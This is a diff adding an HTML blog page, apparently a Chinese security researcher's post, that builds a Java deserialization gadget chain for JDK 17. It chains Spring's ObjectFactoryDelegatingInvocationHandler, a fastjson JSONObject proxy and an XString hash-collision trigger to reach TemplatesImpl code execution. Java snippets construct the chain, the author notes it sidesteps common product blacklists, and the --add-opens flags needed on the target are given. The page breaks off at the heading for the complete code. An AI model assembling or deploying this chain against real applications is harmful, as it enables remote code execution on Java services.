@@ -1,0 +1,814 @@
+
+
+<!DOCTYPE html>
+<html lang="zh-CN" data-default-color-scheme=auto>
+
+
+
+<head>
+  <meta charset="UTF-8">
+  <link rel="apple-touch-icon" sizes="76x76" href="/img/fluid.png">
+  <link rel="icon" href="/img/fluid.png">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=5.0, shrink-to-fit=no">
+  <meta http-equiv="x-ua-compatible" content="ie=edge">
+  
+  <meta name="theme-color" content="#2f4154">
+  <meta name="author" content="unam4">
+  <meta name="keywords" content="">
+  
+    <meta name="description" content="0x01 前提​	最近出了spring下的jdk17 template链。其主要主要利用aop去代理javax.xml.transform.Templates, 这样在出发getoutputProperties时，moudle就是变为了javax.xml.transform  在一个包下，绕过了moudle限制。  在不使用aop代理的时候。 不在一个包下  可见核心就是使用JdkDynamicA">
+<meta property="og:type" content="article">
+<meta property="og:title" content="jdk17+spring+fj杀穿jdk">
+<meta property="og:url" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/index.html">
+<meta property="og:site_name" content="unam4">
+<meta property="og:description" content="0x01 前提​	最近出了spring下的jdk17 template链。其主要主要利用aop去代理javax.xml.transform.Templates, 这样在出发getoutputProperties时，moudle就是变为了javax.xml.transform  在一个包下，绕过了moudle限制。  在不使用aop代理的时候。 不在一个包下  可见核心就是使用JdkDynamicA">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/8340d9dcc73e83c8c441dfe3fc1ae76d.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/3895dd1f8cee6ca0072866028671b37f.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/209c8bd887a943b8c63d3d9fafa7428d.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/01af48bfc67f927160d7862bba4c1f56.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/168276caa4b9a359fe7f74bc9a05b29a.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824155927351.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824160120390.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824171131723.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/0c32a7ee4eb098c79ab82e76b411f28a.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824160549505.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/29f5ab113623cce82970f7162edc4e95.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824161429425.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824162426410.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824162435925.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824163155667.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824163629195.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824163832891.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824164809221.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824165059860.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824165249893.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824165435398.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824165609498.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824170055342.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824170134986.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824170306612.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824170438292.png">
+<meta property="article:published_time" content="2025-11-30T16:50:29.000Z">
+<meta property="article:modified_time" content="2025-11-30T16:51:39.592Z">
+<meta property="article:author" content="unam4">
+<meta property="article:tag" content="java-gadget">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:image" content="https://unam4.github.io/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/8340d9dcc73e83c8c441dfe3fc1ae76d.png">
+  
+  
+    <meta name="referrer" content="no-referrer-when-downgrade">
+  
+  
+  <title>jdk17+spring+fj杀穿jdk - unam4</title>
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/twitter-bootstrap/4.6.1/css/bootstrap.min.css" />
+
+
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/github-markdown-css/4.0.0/github-markdown.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/hint.css/2.7.0/hint.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/fancybox/3.5.7/jquery.fancybox.min.css" />
+
+
+
+<!-- 主题依赖的图标库，不要自行修改 -->
+<!-- Do not modify the link that theme dependent icons -->
+
+<link rel="stylesheet" href="//at.alicdn.com/t/font_1749284_hj8rtnfg7um.css">
+
+
+
+<link rel="stylesheet" href="//at.alicdn.com/t/font_1736178_lbnruvf0jn.css">
+
+
+<link  rel="stylesheet" href="/css/main.css" />
+
+
+  <link id="highlight-css" rel="stylesheet" href="/css/highlight.css" />
+  
+    <link id="highlight-css-dark" rel="stylesheet" href="/css/highlight-dark.css" />
+  
+
+
+
+
+  <script id="fluid-configs">
+    var Fluid = window.Fluid || {};
+    Fluid.ctx = Object.assign({}, Fluid.ctx)
+    var CONFIG = {"hostname":"unam4.github.io","root":"/","version":"1.9.6","typing":{"enable":true,"typeSpeed":70,"cursorChar":"_","loop":false,"scope":[]},"anchorjs":{"enable":true,"element":"h1,h2,h3,h4,h5,h6","placement":"left","visible":"hover","icon":""},"progressbar":{"enable":true,"height_px":3,"color":"#29d","options":{"showSpinner":false,"trickleSpeed":100}},"code_language":{"enable":true,"default":"TEXT"},"copy_btn":true,"image_caption":{"enable":true},"image_zoom":{"enable":true,"img_url_replace":["",""]},"toc":{"enable":true,"placement":"right","headingSelector":"h1,h2,h3,h4,h5,h6","collapseDepth":0},"lazyload":{"enable":true,"loading_img":"/img/loading.gif","onlypost":false,"offset_factor":2},"web_analytics":{"enable":false,"follow_dnt":true,"baidu":null,"google":{"measurement_id":null},"tencent":{"sid":null,"cid":null},"woyaola":null,"cnzz":null,"leancloud":{"app_id":null,"app_key":null,"server_url":null,"path":"window.location.pathname","ignore_local":false}},"search_path":"/local-search.xml","include_content_in_search":true};
+
+    if (CONFIG.web_analytics.follow_dnt) {
+      var dntVal = navigator.doNotTrack || window.doNotTrack || navigator.msDoNotTrack;
+      Fluid.ctx.dnt = dntVal && (dntVal.startsWith('1') || dntVal.startsWith('yes') || dntVal.startsWith('on'));
+    }
+  </script>
+  <script  src="/js/utils.js" ></script>
+  <script  src="/js/color-schema.js" ></script>
+  
+
+
+  
+<meta name="generator" content="Hexo 7.0.0"></head>
+
+
+<body>
+  
+
+  <header>
+    
+
+<div class="header-inner" style="height: 70vh;">
+  <nav id="navbar" class="navbar fixed-top  navbar-expand-lg navbar-dark scrolling-navbar">
+  <div class="container">
+    <a class="navbar-brand" href="/">
+      <strong>unam4&#39;s Blog</strong>
+    </a>
+
+    <button id="navbar-toggler-btn" class="navbar-toggler" type="button" data-toggle="collapse"
+            data-target="#navbarSupportedContent"
+            aria-controls="navbarSupportedContent" aria-expanded="false" aria-label="Toggle navigation">
+      <div class="animated-icon"><span></span><span></span><span></span></div>
+    </button>
+
+    <!-- Collapsible content -->
+    <div class="collapse navbar-collapse" id="navbarSupportedContent">
+      <ul class="navbar-nav ml-auto text-center">
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/" target="_self">
+                <i class="iconfont icon-home-fill"></i>
+                <span>首页</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/archives/" target="_self">
+                <i class="iconfont icon-archive-fill"></i>
+                <span>归档</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/categories/" target="_self">
+                <i class="iconfont icon-category-fill"></i>
+                <span>分类</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/tags/" target="_self">
+                <i class="iconfont icon-tags-fill"></i>
+                <span>标签</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/about/" target="_self">
+                <i class="iconfont icon-user-fill"></i>
+                <span>关于</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/links/" target="_self">
+                <i class="iconfont icon-link-fill"></i>
+                <span>友链</span>
+              </a>
+            </li>
+          
+        
+        
+          <li class="nav-item" id="search-btn">
+            <a class="nav-link" target="_self" href="javascript:;" data-toggle="modal" data-target="#modalSearch" aria-label="Search">
+              <i class="iconfont icon-search"></i>
+            </a>
+          </li>
+          
+        
+        
+          <li class="nav-item" id="color-toggle-btn">
+            <a class="nav-link" target="_self" href="javascript:;" aria-label="Color Toggle">
+              <i class="iconfont icon-dark" id="color-toggle-icon"></i>
+            </a>
+          </li>
+        
+      </ul>
+    </div>
+  </div>
+</nav>
+
+  
+
+<div id="banner" class="banner" parallax=true
+     style="background: url('/img/01.png') no-repeat center center; background-size: cover;">
+  <div class="full-bg-img">
+    <div class="mask flex-center" style="background-color: rgba(0, 0, 0, 0.3)">
+      <div class="banner-text text-center fade-in-up">
+        <div class="h2">
+          
+            <span id="subtitle" data-typed-text="jdk17+spring+fj杀穿jdk"></span>
+          
+        </div>
+
+        
+          
+  <div class="mt-3">
+    
+    
+      <span class="post-meta">
+        <i class="iconfont icon-date-fill" aria-hidden="true"></i>
+        <time datetime="2025-12-01 00:50" pubdate>
+          2025年12月1日 凌晨
+        </time>
+      </span>
+    
+  </div>
+
+  <div class="mt-1">
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-chart"></i>
+        
+          861 字
+        
+      </span>
+    
+
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-clock-fill"></i>
+        
+        
+        
+          8 分钟
+        
+      </span>
+    
+
+    
+    
+  </div>
+
+
+        
+      </div>
+
+      
+    </div>
+  </div>
+</div>
+
+</div>
+
+  </header>
+
+  <main>
+    
+      
+
+<div class="container-fluid nopadding-x">
+  <div class="row nomargin-x">
+    <div class="side-col d-none d-lg-block col-lg-2">
+      
+
+    </div>
+
+    <div class="col-lg-8 nopadding-x-md">
+      <div class="container nopadding-x-md" id="board-ctn">
+        <div id="board">
+          <article class="post-content mx-auto">
+            <h1 id="seo-header">jdk17+spring+fj杀穿jdk</h1>
+            
+            
+              <div class="markdown-body">
+                
+                <h2 id="0x01-前提"><a href="#0x01-前提" class="headerlink" title="0x01 前提"></a>0x01 前提</h2><p>​ 最近出了spring下的jdk17 template链。其主要主要利用aop去代理javax.xml.transform.Templates, 这样在出发getoutputProperties时，moudle就是变为了javax.xml.transform 在一个包下，绕过了moudle限制。</p>
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/8340d9dcc73e83c8c441dfe3fc1ae76d.png" srcset="/img/loading.gif" lazyload alt="8340d9dcc73e83c8c441dfe3fc1ae76d"></p>
+<p>在不使用aop代理的时候。 不在一个包下</p>
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/3895dd1f8cee6ca0072866028671b37f.png" srcset="/img/loading.gif" lazyload alt="3895dd1f8cee6ca0072866028671b37f"></p>
+<p>可见核心就是使用JdkDynamicAopProxy去代理。</p>
+<p>在测试过程中，我发现了高低版本spring的aop 会有 serid不一致的问题。而且由于一般我们都是用jdk8的工具去生成反序列化数据。</p>
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/209c8bd887a943b8c63d3d9fafa7428d.png" srcset="/img/loading.gif" lazyload alt="209c8bd887a943b8c63d3d9fafa7428d"></p>
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/01af48bfc67f927160d7862bba4c1f56.png" srcset="/img/loading.gif" lazyload alt="01af48bfc67f927160d7862bba4c1f56"></p>
+<p>然么这个问题该怎么解决了</p>
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/168276caa4b9a359fe7f74bc9a05b29a.png" srcset="/img/loading.gif" lazyload alt="168276caa4b9a359fe7f74bc9a05b29a"></p>
+<p>使用chains得serdunmp 解析了修改后在重新build。</p>
+<p>但是在继续测试时, 发现了tostring头的serid也不一致</p>
+<figure class="highlight ebnf"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs ebnf"><span class="hljs-attribute">eventtostring</span><br></code></pre></td></tr></table></figure>
+
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824155927351.png" srcset="/img/loading.gif" lazyload alt="image-20250824155927351"></p>
+<figure class="highlight swift"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs swift"><span class="hljs-type">UIDefaults</span><span class="hljs-variable">$TextAndMnemonicHashMap2tostring</span><br></code></pre></td></tr></table></figure>
+
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824160120390.png" srcset="/img/loading.gif" lazyload alt="image-20250824160120390"></p>
+<figure class="highlight mipsasm"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs mipsasm"><span class="hljs-keyword">BadAttributeValueExpException </span>在<span class="hljs-keyword">jdk17 </span>也g了<br></code></pre></td></tr></table></figure>
+
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824171131723.png" srcset="/img/loading.gif" lazyload alt="image-20250824171131723"></p>
+<p>怎么解决了？ 我们知道jdk17绕过主利用动态代理，也就是我们完全可以换一下</p>
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/0c32a7ee4eb098c79ab82e76b411f28a.png" srcset="/img/loading.gif" lazyload alt="0c32a7ee4eb098c79ab82e76b411f28a"></p>
+<p>直接使用cb利用chains的强大拼接功能就可以解决。直接cb打穿jdk！！！</p>
+<p>也可以是用cc里面的tostring去出发，这些也在chains里有。利用cc(<strong>全版本通用</strong>)的CaseInsensitiveMap去出发，借助于第三方依赖来进行tostring，这样就不会有serid的问题</p>
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824160549505.png" srcset="/img/loading.gif" lazyload alt="image-20250824160549505"></p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><code class="hljs java">    <span class="hljs-comment">//cc4 换org.apache.commons.collections4.map.CaseInsensitiveMap</span><br><span class="hljs-type">Map</span> <span class="hljs-variable">s</span> <span class="hljs-operator">=</span> (Map) utils.createWithoutConstructor(<span class="hljs-string">&quot;org.apache.commons.collections.map.CaseInsensitiveMap&quot;</span>);<br>    Class&lt;?&gt; nodeB;<br>    nodeB = Class.forName(<span class="hljs-string">&quot;org.apache.commons.collections.map.AbstractHashedMap$HashEntry&quot;</span>);<br><br>    <span class="hljs-type">Constructor</span>&lt;?&gt; <span class="hljs-variable">nodeCons</span> <span class="hljs-operator">=</span> nodeB.getDeclaredConstructor(nodeB, <span class="hljs-type">int</span>.class, Object.class, Object.class);<br>    nodeCons.setAccessible(<span class="hljs-literal">true</span>);<br>    <span class="hljs-type">Object</span> <span class="hljs-variable">tbl</span> <span class="hljs-operator">=</span> Array.newInstance(nodeB, <span class="hljs-number">1</span>);<br>    Array.set(tbl, <span class="hljs-number">0</span>, nodeCons.newInstance(<span class="hljs-literal">null</span>, <span class="hljs-number">0</span>, toStringObj, toStringObj));<br>    utils.setFieldValue(s, <span class="hljs-string">&quot;data&quot;</span>, tbl);<br>    utils.setFieldValue(s, <span class="hljs-string">&quot;size&quot;</span>, <span class="hljs-number">1</span>);<br></code></pre></td></tr></table></figure>
+
+<p>具体构造如上。</p>
+<p>但是这样都不太符合懒人选择,要选来选去,还要考虑jdk带来的serid 影响。</p>
+<h3 id="0x02-分析"><a href="#0x02-分析" class="headerlink" title="0x02 分析"></a>0x02 分析</h3><p>​ so? 我们肯定是希望找一个在jdk8和在jdk17上 serid都一致的出发头，最后不依赖第三方，这也是为了以后方便拼接。所以com.sun.org.apache.xpath.internal.objects.XString就来了。</p>
+<p>com.sun.org.apache.xpath.internal.objects.XString</p>
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/29f5ab113623cce82970f7162edc4e95.png" srcset="/img/loading.gif" lazyload alt="29f5ab113623cce82970f7162edc4e95"></p>
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824161429425.png" srcset="/img/loading.gif" lazyload alt="image-20250824161429425"></p>
+<p>他们的serid以及子类是一样的。</p>
+<p>也就是我们只需要利用xstring的equals来出发tostring就好了。也就是把hascode搞一致就行了</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><code class="hljs java">        <span class="hljs-type">Class</span>&lt;?&gt; <span class="hljs-variable">aClass1</span> <span class="hljs-operator">=</span> Class.forName(<span class="hljs-string">&quot;com.sun.org.apache.xpath.internal.objects.XStringForChars&quot;</span>);<br>        <span class="hljs-type">Object</span> <span class="hljs-variable">xstring</span> <span class="hljs-operator">=</span> utils.createWithoutConstructor(aClass1);<br>        utils.setFieldValue(xstring,<span class="hljs-string">&quot;m_obj&quot;</span>,<span class="hljs-keyword">new</span> <span class="hljs-title class_">char</span>[]&#123;&#125;);<br>        <span class="hljs-type">HashMap</span> <span class="hljs-variable">hashMap1</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">HashMap</span>();<br>        <span class="hljs-type">HashMap</span> <span class="hljs-variable">hashMap2</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">HashMap</span>();<br><span class="hljs-comment">//zZ,yy 也行</span><br>        hashMap1.put(<span class="hljs-string">&quot;通话&quot;</span>,xstring);<br>        hashMap1.put(<span class="hljs-string">&quot;重地&quot;</span>,node);<br>        hashMap2.put(<span class="hljs-string">&quot;重地&quot;</span>,xstring);<br>        hashMap2.put(<span class="hljs-string">&quot;通话&quot;</span>,node);<br>        <span class="hljs-type">HashMap</span>&lt;Object, Object&gt; <span class="hljs-variable">map</span> <span class="hljs-operator">=</span> utils.makeMap(hashMap1, hashMap2);<br></code></pre></td></tr></table></figure>
+
+<p>总结一下就是这样就行了，两个map的hashcode会一致，进而出发<strong>xstring.equals.node</strong>。这样我们在jdk8生成的序列化就可以在jdk17上用了。</p>
+<p>现在就是aop高低版本下的serid不一致。或者我们不妨在限制一下</p>
+<figure class="highlight stylus"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs stylus">org<span class="hljs-selector-class">.springframework</span><span class="hljs-selector-class">.aop</span><span class="hljs-selector-class">.framework</span>.JdkDynamicAopProxy<br></code></pre></td></tr></table></figure>
+
+<p>在黑名单的情况（许多产品的黑名单里常客。）</p>
+<h3 id="0x03-spring-fj"><a href="#0x03-spring-fj" class="headerlink" title="0x03 spring+fj"></a>0x03 spring+fj</h3><p>​ 这里也发现可以用org.springframework.beans.factory.support.AutowireUtils.ObjectFactoryDelegatingInvocationHandler来进行替代，它在高低版本的sprinh中也没有serid的问题（<strong>我测试高低版本没有，aop是会包serid不一致</strong>）</p>
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824162426410.png" srcset="/img/loading.gif" lazyload alt="image-20250824162426410"></p>
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824162435925.png" srcset="/img/loading.gif" lazyload alt="image-20250824162435925"></p>
+<p>ObjectFactory接口的getter然后会返回一个泛型T。</p>
+<p>也就是我们使用这个ObjectFactoryDelegatingInvocationHandler去javax.xml.transform.Templates, 然后在<strong>objectFactory.getObject()<strong>返回一个</strong>templatesImpl</strong>就可以达到和aop代理一样的效果了。</p>
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824163155667.png" srcset="/img/loading.gif" lazyload alt="image-20250824163155667"></p>
+<p>但是显然在spring里是没有的。但是它也是个接口,还可以通过动态代理来返回templatesImpl对象</p>
+<p>在查找资料的时候发现了补天社区有大哥文章中有现成的。</p>
+<p>com.alibaba.fastjson.JSONObject#invoke</p>
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824163629195.png" srcset="/img/loading.gif" lazyload alt="image-20250824163629195"></p>
+<p>它会从map中获取vaule，然后调用TypeUtils.cast进行强转后返回。method.getGenericReturnType()它会获取强转的类型。 最巧的来了</p>
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824163832891.png" srcset="/img/loading.gif" lazyload alt="image-20250824163832891"></p>
+<p>利用jsonobject代理ObjectFactory接口 那么然后强转的就是T，也就是可以成功返回一个templatesImpl对象，不会导致强转类型失败。</p>
+<p>整理一下代码</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-type">HashMap</span>&lt;String, Object&gt; <span class="hljs-variable">hashMap</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">HashMap</span>&lt;&gt;();<br> hashMap.put(<span class="hljs-string">&quot;object&quot;</span>, templates);<br><br> <span class="hljs-type">JSONObject</span> <span class="hljs-variable">jsonObject</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">JSONObject</span>(hashMap);<br><br> <span class="hljs-type">Object</span> <span class="hljs-variable">o2</span> <span class="hljs-operator">=</span> Proxy.newProxyInstance(Thread.currentThread().getContextClassLoader(),<span class="hljs-keyword">new</span> <span class="hljs-title class_">Class</span>[]&#123;ObjectFactory.class&#125;,jsonObject);<br> <span class="hljs-type">Object</span> <span class="hljs-variable">inv</span> <span class="hljs-operator">=</span> utils.createWithoutConstructor(<span class="hljs-string">&quot;org.springframework.beans.factory.support.AutowireUtils$ObjectFactoryDelegatingInvocationHandler&quot;</span>);<br> utils.setFieldValue(inv, <span class="hljs-string">&quot;objectFactory&quot;</span>, o2);<br><br> <span class="hljs-type">Object</span> <span class="hljs-variable">o</span> <span class="hljs-operator">=</span> Proxy.newProxyInstance(Thread.currentThread().getContextClassLoader(),<span class="hljs-keyword">new</span> <span class="hljs-title class_">Class</span>[]&#123;Templates.class&#125;,(InvocationHandler)inv);<br> <span class="hljs-type">JSONArray</span> <span class="hljs-variable">objects</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">JSONArray</span>();<br> objects.add(o);<br> <span class="hljs-type">XString</span> <span class="hljs-variable">xstring</span><span class="hljs-operator">=</span><span class="hljs-keyword">new</span> <span class="hljs-title class_">XString</span>(<span class="hljs-string">&quot;&quot;</span>);<br> <span class="hljs-type">HashMap</span> <span class="hljs-variable">hashMap1</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">HashMap</span>();<br> <span class="hljs-type">HashMap</span> <span class="hljs-variable">hashMap2</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">HashMap</span>();<br> hashMap1.put(<span class="hljs-string">&quot;通话&quot;</span>,xstring);<br> hashMap1.put(<span class="hljs-string">&quot;重地&quot;</span>,objects);<br> hashMap2.put(<span class="hljs-string">&quot;重地&quot;</span>,xstring);<br> hashMap2.put(<span class="hljs-string">&quot;通话&quot;</span>,objects);<br> <span class="hljs-type">HashMap</span>&lt;Object, Object&gt; <span class="hljs-variable">map</span> <span class="hljs-operator">=</span> utils.makeMap(hashMap1, hashMap2);<br></code></pre></td></tr></table></figure>
+
+<h3 id="0x04-坑"><a href="#0x04-坑" class="headerlink" title="0x04 坑"></a>0x04 坑</h3><p>​ 我们知道fastjson在1.2.48以后原生序列化是有了自己的readObject。</p>
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824164809221.png" srcset="/img/loading.gif" lazyload alt="image-20250824164809221"></p>
+<p>SecureObjectInputStream重写了resolveClass，调用了<code>checkAutoType</code>检查。</p>
+<p>具体原理可以查看y4tacker师傅的博客</p>
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824165059860.png" srcset="/img/loading.gif" lazyload alt="image-20250824165059860"></p>
+<p>在jdk8下生成好数据后，</p>
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824165249893.png" srcset="/img/loading.gif" lazyload alt="image-20250824165249893"></p>
+<p>jdk17下 还是调用不了。</p>
+<p>简单说明一下原因</p>
+<p>com.alibaba.fastjson.JSONObject#readObject</p>
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824165435398.png" srcset="/img/loading.gif" lazyload alt="image-20250824165435398"></p>
+<p>com.alibaba.fastjson.JSONObject.SecureObjectInputStream</p>
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824165609498.png" srcset="/img/loading.gif" lazyload alt="image-20250824165609498"></p>
+<p>fj的SecureObjectInputStream 在反序列的时候使用了反射，但是由于没有导包，然后没有预期的绕过。所以我们加上**–add-opens java.base&#x2F;java.io&#x3D;ALL-UNNAMED**即可。</p>
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824170055342.png" srcset="/img/loading.gif" lazyload alt="image-20250824170055342"></p>
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824170134986.png" srcset="/img/loading.gif" lazyload alt="image-20250824170134986"></p>
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824170306612.png" srcset="/img/loading.gif" lazyload alt="image-20250824170306612"></p>
+<p>基本上高jdk的web应用都会开发这个包.</p>
+<p><img src="/2025/12/01/jdk17-spring-fj%E6%9D%80%E7%A9%BFjdk/image-20250824170438292.png" srcset="/img/loading.gif" lazyload alt="image-20250824170438292"></p>
+<p>开发包后，再次执行 成功弹出。</p>
+<p>至此在spring+fj的依赖下，我们得到了一条在jdk17可用且不用考虑serid带来影响的链子。</p>
+<p>完整代码</p>
+<p>导包</p>
+<figure class="highlight csharp"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs csharp">--<span class="hljs-keyword">add</span>-opens java.<span class="hljs-keyword">base</span>/java.lang=ALL-UNNAMED    --<span class="hljs-keyword">add</span>-opens java.<span class="hljs-keyword">base</span>/java.io=ALL-UNNAMED<br></code></pre></td></tr></table></figure>
+
